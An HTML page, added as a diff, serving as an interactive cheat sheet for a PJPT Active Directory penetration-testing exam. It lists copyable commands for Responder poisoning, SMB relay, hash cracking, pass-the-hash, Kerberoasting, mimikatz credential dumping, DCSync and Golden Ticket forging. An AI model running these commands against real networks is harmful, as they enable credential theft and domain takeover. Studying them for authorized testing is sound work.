@@ -1,0 +1,329 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="claude:viewport-fit-sides" content="cover">
+<title>PJPT Attack Chain</title>
+<style>
+  :root{
+    --bg:#0e141b; --panel:#161f2b; --panel-2:#1c2838; --line:#263447;
+    --fg:#e7eef6; --muted:#8aa0b6; --faint:#60748c;
+    --accent:#35d6a6;
+    --g-foot:#35d6a6; --g-enum:#4fc3e0; --g-lat:#f2b347; --g-dom:#8b7cf0; --g-rep:#f2778f;
+    --warn-bg:#2a2314; --warn-fg:#f2c14e; --warn-bar:#d99a2b;
+    --chip-bg:#1d2a3a; --radius:14px;
+    --mono:"IBM Plex Mono",ui-monospace,SFMono-Regular,Menlo,monospace;
+    --sans:"IBM Plex Sans",system-ui,-apple-system,sans-serif;
+    color-scheme:dark;
+  }
+  @media (prefers-color-scheme:light){
+    :root:not([data-theme="dark"]){
+      --bg:#f4f7fa; --panel:#ffffff; --panel-2:#f0f4f8; --line:#d8e1ea;
+      --fg:#17222e; --muted:#54657a; --faint:#8295a8; --accent:#0f9e78;
+      --g-foot:#0f9e78; --g-enum:#1f8fb0; --g-lat:#b9791a; --g-dom:#5a4bc4; --g-rep:#c74e68;
+      --warn-bg:#fdf3dc; --warn-fg:#8a5a12; --warn-bar:#e0a53a; --chip-bg:#eef3f8; color-scheme:light;
+    }
+  }
+  :root[data-theme="light"]{
+    --bg:#f4f7fa; --panel:#ffffff; --panel-2:#f0f4f8; --line:#d8e1ea;
+    --fg:#17222e; --muted:#54657a; --faint:#8295a8; --accent:#0f9e78;
+    --g-foot:#0f9e78; --g-enum:#1f8fb0; --g-lat:#b9791a; --g-dom:#5a4bc4; --g-rep:#c74e68;
+    --warn-bg:#fdf3dc; --warn-fg:#8a5a12; --warn-bar:#e0a53a; --chip-bg:#eef3f8; color-scheme:light;
+  }
+  *{box-sizing:border-box}
+  body{background:var(--bg);color:var(--fg);font-family:var(--sans);line-height:1.5;margin:0}
+  .wrap{max-width:880px;margin:0 auto;padding-left:max(16px,env(safe-area-inset-left,0px));padding-right:max(16px,env(safe-area-inset-right,0px))}
+  header{position:sticky;top:env(safe-area-inset-top,0px);z-index:20;background:var(--bg);border-bottom:1px solid var(--line)}
+  body::before{content:"";position:fixed;inset:0 0 auto;height:env(safe-area-inset-top,0px);z-index:21;background:var(--bg)}
+  .head-inner{max-width:880px;margin:0 auto;padding-left:max(16px,env(safe-area-inset-left,0px));padding-right:max(16px,env(safe-area-inset-right,0px));padding-block:14px}
+  .brand{display:flex;align-items:baseline;gap:10px;flex-wrap:wrap}
+  h1{font-family:var(--mono);font-size:1.22rem;font-weight:600;margin:0;letter-spacing:-.01em}
+  .by{font-size:.72rem;color:var(--faint);font-family:var(--mono)}
+  .tag{color:var(--accent)}
+  .controls{display:flex;gap:8px;margin-top:12px;flex-wrap:wrap;align-items:center}
+  #q{flex:1;min-width:0;background:var(--panel);border:1px solid var(--line);color:var(--fg);
+     font-family:var(--mono);font-size:.9rem;padding:9px 12px;border-radius:10px}
+  #q::placeholder{color:var(--faint)}
+  #q:focus{outline:2px solid var(--accent);outline-offset:1px}
+  .btn{background:var(--panel);border:1px solid var(--line);color:var(--muted);font-family:var(--mono);
+       font-size:.8rem;padding:9px 12px;border-radius:10px;cursor:pointer;white-space:nowrap}
+  .btn:hover{color:var(--fg);border-color:var(--accent)}
+  main{padding-block:18px 48px}
+  .lead{color:var(--muted);font-size:.86rem;background:var(--panel);border:1px solid var(--line);
+        border-left:3px solid var(--accent);border-radius:12px;padding:11px 14px;margin:4px 0 6px}
+  .lead b{color:var(--fg)}
+  .flow{font-family:var(--mono);font-size:.74rem;color:var(--faint);margin:10px 2px 0;line-height:1.7}
+  .grouplbl{font-family:var(--mono);font-size:.72rem;letter-spacing:.12em;text-transform:uppercase;
+            color:var(--faint);margin:22px 4px 10px;display:flex;align-items:center;gap:8px}
+  .grouplbl::before{content:"";width:9px;height:9px;border-radius:50%;background:var(--gc)}
+  .phase{background:var(--panel);border:1px solid var(--line);border-left:3px solid var(--gc);
+         border-radius:var(--radius);margin:10px 0;overflow:hidden}
+  .phase.hidden{display:none}
+  .phead{display:flex;align-items:center;gap:12px;padding:14px 16px;cursor:pointer;user-select:none}
+  .num{flex:none;width:30px;height:30px;border-radius:8px;background:var(--panel-2);color:var(--gc);
+       font-family:var(--mono);font-weight:600;font-size:.9rem;display:flex;align-items:center;justify-content:center}
+  .pttl{flex:1;min-width:0}
+  .pttl .nm{font-weight:600;font-size:1rem}
+  .pttl .goal{color:var(--muted);font-size:.84rem;margin-top:1px}
+  .chev{flex:none;color:var(--faint);transition:transform .18s ease;font-family:var(--mono)}
+  .phase.open .chev{transform:rotate(90deg)}
+  .body{border-top:1px solid var(--line);padding:4px 16px 16px;display:none}
+  .phase.open .body{display:block}
+  .seclbl{font-family:var(--mono);font-size:.7rem;letter-spacing:.1em;text-transform:uppercase;
+          color:var(--faint);margin:14px 0 6px}
+  ul.moves{list-style:none;margin:0;padding:0;display:flex;flex-direction:column;gap:5px}
+  ul.moves li{position:relative;padding-left:16px;font-size:.9rem;color:var(--fg)}
+  ul.moves li::before{content:"▸";position:absolute;left:0;color:var(--gc);font-size:.8rem}
+  ul.moves li b{color:var(--gc);font-weight:600}
+  .cmd{position:relative;background:var(--panel-2);border:1px solid var(--line);border-left:3px solid var(--gc);
+       border-radius:8px;margin:6px 0;overflow-x:auto}
+  .cmd code{display:block;font-family:var(--mono);font-size:.81rem;color:var(--fg);padding:9px 46px 9px 12px;white-space:pre}
+  .cmd .cmt{color:var(--faint)}
+  .copy{position:absolute;top:6px;right:6px;background:transparent;border:1px solid var(--line);color:var(--faint);
+        font-family:var(--mono);font-size:.68rem;padding:2px 7px;border-radius:6px;cursor:pointer}
+  .copy:hover{color:var(--fg);border-color:var(--gc)}
+  .copy.ok{color:var(--accent);border-color:var(--accent)}
+  .warn{background:var(--warn-bg);border:1px solid var(--warn-bar);border-left:3px solid var(--warn-bar);
+        border-radius:8px;padding:8px 11px;margin:8px 0;font-size:.82rem;color:var(--warn-fg)}
+  .warn b{font-weight:600}
+  .hashrow{font-family:var(--mono);font-size:.78rem;color:var(--muted);margin:6px 0 2px}
+  .hashrow b{color:var(--fg)}
+  .nores{display:none;text-align:center;color:var(--muted);font-family:var(--mono);padding:40px 0}
+  .nores.show{display:block}
+  footer{border-top:1px solid var(--line);color:var(--faint);font-family:var(--mono);font-size:.74rem;
+         padding-block:18px 10px;line-height:1.8;margin-top:24px}
+  @media (prefers-reduced-motion:reduce){*{transition:none!important}}
+  @media print{
+    :root{--bg:#fff;--panel:#fff;--panel-2:#f5f7fa;--line:#c7d0da;--fg:#111;--muted:#333;--faint:#666;
+           --g-foot:#0a7f5f;--g-enum:#1a7f9c;--g-lat:#9a6410;--g-dom:#4a3da8;--g-rep:#b23a52;--warn-bg:#fdf6e3;--warn-fg:#6a4a10;--warn-bar:#c99a2b;}
+    header .controls,.chev{display:none!important}
+    header{position:static;border-bottom:2px solid #000}
+    .phase{break-inside:avoid;border:1px solid #c7d0da!important}
+    .phase .body{display:block!important}
+    .copy{display:none!important}
+    body{font-size:10.5px}
+    .cmd code{font-size:9.5px;padding-right:12px}
+  }
+</style>
+</head>
+<body>
+<header>
+  <div class="head-inner">
+    <div class="brand">
+      <h1>PJPT <span class="tag">Attack Chain</span></h1>
+      <span class="by">// Red</span>
+    </div>
+    <div class="controls">
+      <input id="q" type="text" placeholder="search an attack or tool…  (try 'responder', 'kerberoast', 'dcsync')" autocomplete="off" aria-label="Search">
+      <button class="btn" id="expand">expand all</button>
+      <button class="btn" id="collapse">collapse all</button>
+      <button class="btn" id="print" onclick="window.print()">print</button>
+      <button class="btn" id="theme" title="toggle theme">◐</button>
+    </div>
+  </div>
+</header>
+
+<main class="wrap">
+  <div class="lead"><b>PJPT = internal Active Directory, no external phase.</b> You're dropped on the network. Goal: get one credential → map the domain → move laterally → become Domain Admin → own the DC. Screenshot everything — <b>the report is graded.</b>
+    <div class="flow">no-creds foothold → first credential → BloodHound → lateral move → Domain Admin → DCSync → own DC → report</div>
+  </div>
+
+  <div class="grouplbl" style="--gc:var(--g-foot)">1 · Foothold — no credentials yet</div>
+
+  <div class="phase open" style="--gc:var(--g-foot)">
+    <div class="phead"><div class="num">1</div><div class="pttl"><div class="nm">LLMNR / NBT-NS Poisoning</div><div class="goal">Responder → capture &amp; crack NetNTLMv2</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <ul class="moves"><li>When a host mistypes a share name, Windows falls back to LLMNR/NBT-NS broadcast. Responder answers "that's me" and the victim sends its <b>NetNTLMv2</b> hash.</li></ul>
+      <div class="cmd"><button class="copy">copy</button><code>sudo responder -I eth0 -dwv        <span class="cmt"># poison &amp; capture, verbose</span>
+<span class="cmt"># hashes land in /usr/share/responder/logs/</span></code></div>
+      <div class="cmd"><button class="copy">copy</button><code>hashcat -m 5600 hashes.txt /usr/share/wordlists/rockyou.txt</code></div>
+      <div class="warn"><b>NetNTLMv2 cannot be passed</b> (not an NT hash) — you must <b>crack it</b> or <b>relay it</b> (next card). Mode <b>5600</b>.</div>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-foot)">
+    <div class="phead"><div class="num">2</div><div class="pttl"><div class="nm">SMB Relay</div><div class="goal">Relay the hash where signing is OFF</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <ul class="moves"><li>If you can't crack it: <b>relay</b> the NetNTLMv2 straight to another machine — works only where <b>SMB signing is not required</b>, and the user is local admin on the target.</li></ul>
+      <div class="seclbl">Find relay targets (signing not required)</div>
+      <div class="cmd"><button class="copy">copy</button><code>nxc smb 10.10.10.0/24 --gen-relay-list targets.txt
+<span class="cmt"># or: nmap --script smb2-security-mode -p445 10.10.10.0/24</span></code></div>
+      <div class="seclbl">Turn Responder's SMB+HTTP OFF, then relay</div>
+      <div class="cmd"><button class="copy">copy</button><code><span class="cmt"># in /etc/responder/Responder.conf set SMB = Off, HTTP = Off</span>
+sudo responder -I eth0 -dwv
+impacket-ntlmrelayx -tf targets.txt -smb2support        <span class="cmt"># dumps SAM</span>
+<span class="cmt"># -i  = SOCKS/interactive   |   -c "whoami"  = run a command</span></code></div>
+    </div>
+  </div>
+
+  <div class="grouplbl" style="--gc:var(--g-enum)">2 · Enumerate — you now hold a credential</div>
+
+  <div class="phase" style="--gc:var(--g-enum)">
+    <div class="phead"><div class="num">3</div><div class="pttl"><div class="nm">Domain enumeration</div><div class="goal">Users, groups, shares, policy</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code>nxc smb DC-IP -u USER -p 'PASS' --users --groups --shares --pass-pol
+enum4linux-ng -A DC-IP
+ldapdomaindump -u 'DOMAIN\USER' -p 'PASS' DC-IP</code></div>
+      <ul class="moves"><li>Note the <b>password policy</b> (lockout threshold) before you spray anything.</li><li>Flag anyone in <b>Domain Admins</b> and any <b>service accounts</b> (SPNs = Kerberoast targets).</li></ul>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-enum)">
+    <div class="phead"><div class="num">4</div><div class="pttl"><div class="nm">BloodHound</div><div class="goal">Map the shortest path to Domain Admin</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="seclbl">Collect (from Linux, with creds)</div>
+      <div class="cmd"><button class="copy">copy</button><code>bloodhound-python -u USER -p 'PASS' -d DOMAIN -ns DC-IP -c all</code></div>
+      <div class="seclbl">Or from a domain-joined Windows host</div>
+      <div class="cmd"><button class="copy">copy</button><code>SharpHound.exe -c All          <span class="cmt"># or  Invoke-BloodHound -CollectionMethod All</span></code></div>
+      <ul class="moves"><li>Import the <b>.zip</b> into the BloodHound GUI. Run <b>"Shortest Paths to Domain Admins"</b> and mark your owned users as <b>Owned</b>.</li><li>Look for: <b>Kerberoastable users</b>, <b>AS-REP roastable</b>, <b>ACL abuse</b> edges (GenericAll/WriteDACL), admin-of relationships.</li></ul>
+    </div>
+  </div>
+
+  <div class="grouplbl" style="--gc:var(--g-lat)">3 · Lateral movement</div>
+
+  <div class="phase" style="--gc:var(--g-lat)">
+    <div class="phead"><div class="num">5</div><div class="pttl"><div class="nm">Password spray / reuse</div><div class="goal">One password, many users</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code>nxc smb 10.10.10.0/24 -u users.txt -p 'Password1' --continue-on-success</code></div>
+      <div class="warn"><b>Watch the lockout policy.</b> Spray ONE password across all users, wait, then the next — never many passwords at one user.</div>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-lat)">
+    <div class="phead"><div class="num">6</div><div class="pttl"><div class="nm">Pass-the-Hash</div><div class="goal">Authenticate with the NT hash, no cracking</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="seclbl">Spray the hash → find where you're admin (Pwn3d!)</div>
+      <div class="cmd"><button class="copy">copy</button><code>nxc smb 10.10.10.0/24 -u USER -H &lt;NThash&gt;</code></div>
+      <div class="seclbl">Get a shell on a box where it's local admin</div>
+      <div class="cmd"><button class="copy">copy</button><code>impacket-psexec DOMAIN/USER@TARGET -hashes :&lt;NThash&gt;    <span class="cmt"># SYSTEM shell</span>
+<span class="cmt"># also: impacket-wmiexec / impacket-smbexec / evil-winrm -u USER -H &lt;NThash&gt;</span></code></div>
+      <div class="warn"><b>Local admin on one box → dump its SAM</b> (secretsdump) → new local/cached hashes → spray again. That loop is how you spread.</div>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-lat)">
+    <div class="phead"><div class="num">7</div><div class="pttl"><div class="nm">Kerberoasting</div><div class="goal">Crack a service account (SPN) offline</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <ul class="moves"><li>Any domain user can request a service ticket (TGS) for an account with an <b>SPN</b>. The ticket is encrypted with the service account's password hash → crack offline.</li></ul>
+      <div class="cmd"><button class="copy">copy</button><code>impacket-GetUserSPNs DOMAIN/USER:'PASS' -dc-ip DC-IP -request</code></div>
+      <div class="cmd"><button class="copy">copy</button><code>hashcat -m 13100 tgs.txt /usr/share/wordlists/rockyou.txt</code></div>
+      <ul class="moves"><li>Service accounts are often over-privileged (Domain Admin) → cracking one can be instant game-over.</li></ul>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-lat)">
+    <div class="phead"><div class="num">8</div><div class="pttl"><div class="nm">AS-REP Roasting</div><div class="goal">Crack users with pre-auth disabled</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code>impacket-GetNPUsers DOMAIN/ -usersfile users.txt -dc-ip DC-IP -no-pass -format hashcat</code></div>
+      <div class="cmd"><button class="copy">copy</button><code>hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt</code></div>
+      <ul class="moves"><li>Works on accounts with <b>"Do not require Kerberos preauthentication"</b> set — no credential needed to request the hash.</li></ul>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-lat)">
+    <div class="phead"><div class="num">9</div><div class="pttl"><div class="nm">Token impersonation</div><div class="goal">Steal a logged-on DA's token</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <ul class="moves"><li>Once you're <b>SYSTEM / local admin</b> on a box, impersonate any token present — if a Domain Admin is logged in there, you become them.</li></ul>
+      <div class="cmd"><button class="copy">copy</button><code><span class="cmt"># meterpreter:</span>
+load incognito
+list_tokens -u
+impersonate_token "DOMAIN\\Administrator"</code></div>
+      <ul class="moves"><li>Or <b>mimikatz</b>: <code>sekurlsa::logonpasswords</code> to pull hashes/plaintext from LSASS.</li></ul>
+    </div>
+  </div>
+
+  <div class="grouplbl" style="--gc:var(--g-dom)">4 · Domain Admin → own the DC</div>
+
+  <div class="phase" style="--gc:var(--g-dom)">
+    <div class="phead"><div class="num">10</div><div class="pttl"><div class="nm">ACL &amp; GPP abuse</div><div class="goal">BloodHound edges &amp; SYSVOL passwords</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <ul class="moves"><li><b>GPP cpassword</b>: old Group Policy Preferences left an AES-encrypted password in SYSVOL — the key is public, so it decrypts.</li></ul>
+      <div class="cmd"><button class="copy">copy</button><code>nxc smb DC-IP -u USER -p 'PASS' -M gpp_password
+<span class="cmt"># or find Groups.xml in SYSVOL and:  gpp-decrypt &lt;cpassword&gt;</span></code></div>
+      <ul class="moves"><li><b>ACL edges</b> from BloodHound (GenericAll / WriteDACL / ForceChangePassword) → reset a privileged user's password or add yourself to a group.</li></ul>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-dom)">
+    <div class="phead"><div class="num">11</div><div class="pttl"><div class="nm">DCSync</div><div class="goal">Dump every hash in the domain</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <ul class="moves"><li>With <b>DCSync rights</b> (Domain Admin, or delegated replication) you ask the DC to replicate — handing you <b>every</b> account's NT hash, including <b>krbtgt</b> and <b>Administrator</b>.</li></ul>
+      <div class="cmd"><button class="copy">copy</button><code>impacket-secretsdump DOMAIN/USER:'PASS'@DC-IP
+<span class="cmt"># or just one account:  -just-dc-user Administrator  /  -just-dc-user krbtgt</span></code></div>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-dom)">
+    <div class="phead"><div class="num">12</div><div class="pttl"><div class="nm">Own the DC</div><div class="goal">SYSTEM on the Domain Controller = done</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <div class="cmd"><button class="copy">copy</button><code>impacket-psexec Administrator@DC-IP -hashes :&lt;NThash&gt;
+<span class="cmt"># or: evil-winrm -i DC-IP -u Administrator -H &lt;NThash&gt;</span>
+whoami        <span class="cmt"># nt authority\system  → domain compromised</span></code></div>
+      <div class="warn"><b>This is the exam win.</b> Screenshot <code>whoami</code> on the DC + the Administrator hash. That's your proof of full domain compromise.</div>
+    </div>
+  </div>
+
+  <div class="phase" style="--gc:var(--g-dom)">
+    <div class="phead"><div class="num">13</div><div class="pttl"><div class="nm">Golden Ticket (persistence)</div><div class="goal">krbtgt hash = forge any ticket</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <ul class="moves"><li>With the <b>krbtgt</b> NT hash + domain SID you forge a TGT for <b>any</b> user — total, lasting domain control. (Demonstrate, don't abuse, on exam.)</li></ul>
+      <div class="cmd"><button class="copy">copy</button><code>impacket-ticketer -nthash &lt;KRBTGT_HASH&gt; -domain-sid &lt;S-1-5-21-...&gt; -domain DOMAIN Administrator
+<span class="cmt"># mimikatz: kerberos::golden /user:Administrator /domain:.. /sid:.. /krbtgt:.. /ptt</span></code></div>
+    </div>
+  </div>
+
+  <div class="grouplbl" style="--gc:var(--g-rep)">5 · Exam discipline</div>
+
+  <div class="phase" style="--gc:var(--g-rep)">
+    <div class="phead"><div class="num">14</div><div class="pttl"><div class="nm">Track creds &amp; write as you go</div><div class="goal">The report is half the exam</div></div><div class="chev">›</div></div>
+    <div class="body">
+      <ul class="moves">
+        <li><b>Keep a live credential table:</b> user · password/hash · where it works · what it's admin of. You'll reuse creds constantly — losing track costs you the exam.</li>
+        <li><b>Screenshot every step</b> as you do it — command + output, with the target visible. You can't re-create these later.</li>
+        <li><b>Methodology order:</b> no-creds attacks first (Responder/relay) → first cred → <b>always BloodHound before guessing</b> → lateral → DA → DCSync → DC.</li>
+        <li><b>Lockout discipline:</b> one password across many users, never many passwords at one user.</li>
+        <li><b>Note the "so what"</b> for each finding — impact + a remediation. That's what turns a hack into a passing report.</li>
+      </ul>
+      <div class="seclbl">Hashcat modes you'll need</div>
+      <div class="hashrow"><b>5600</b> NetNTLMv2 (Responder) · <b>13100</b> Kerberoast TGS · <b>18200</b> AS-REP · <b>1000</b> NTLM</div>
+    </div>
+  </div>
+
+  <div class="nores" id="nores">no match — try another term</div>
+
+  <footer>
+    Responder → crack/relay → BloodHound → PtH / Kerberoast → Domain Admin → DCSync → own the DC → report<br>
+    Built by Red as part of my PNPT prep · Built with AI assistance for formatting<br>
+    Licensed CC BY-NC 4.0 — free to use and share with credit, not for sale.
+  </footer>
+</main>
+
+<script>
+  var phs=[].slice.call(document.querySelectorAll('.phase'));
+  phs.forEach(function(p){p.querySelector('.phead').addEventListener('click',function(){p.classList.toggle('open')})});
+  document.getElementById('expand').addEventListener('click',function(){phs.forEach(function(p){if(!p.classList.contains('hidden'))p.classList.add('open')})});
+  document.getElementById('collapse').addEventListener('click',function(){phs.forEach(function(p){p.classList.remove('open')})});
+  var q=document.getElementById('q'),nores=document.getElementById('nores');
+  q.addEventListener('input',function(){
+    var t=q.value.trim().toLowerCase(),any=false;
+    phs.forEach(function(p){
+      var hit=!t||p.textContent.toLowerCase().indexOf(t)>-1;
+      p.classList.toggle('hidden',!hit); if(hit){any=true; if(t)p.classList.add('open');}
+    });
+    nores.classList.toggle('show',!any);
+  });
+  [].slice.call(document.querySelectorAll('.copy')).forEach(function(b){
+    b.addEventListener('click',function(e){
+      e.stopPropagation();
+      var code=b.parentElement.querySelector('code').innerText;
+      navigator.clipboard.writeText(code).then(function(){b.textContent='copied';b.classList.add('ok');setTimeout(function(){b.textContent='copy';b.classList.remove('ok')},1200)});
+    });
+  });
+  document.getElementById('theme').addEventListener('click',function(){
+    var cur=document.documentElement.getAttribute('data-theme');
+    document.documentElement.setAttribute('data-theme',cur==='light'?'dark':'light');
+  });
+</script>
+</body>
+</html>
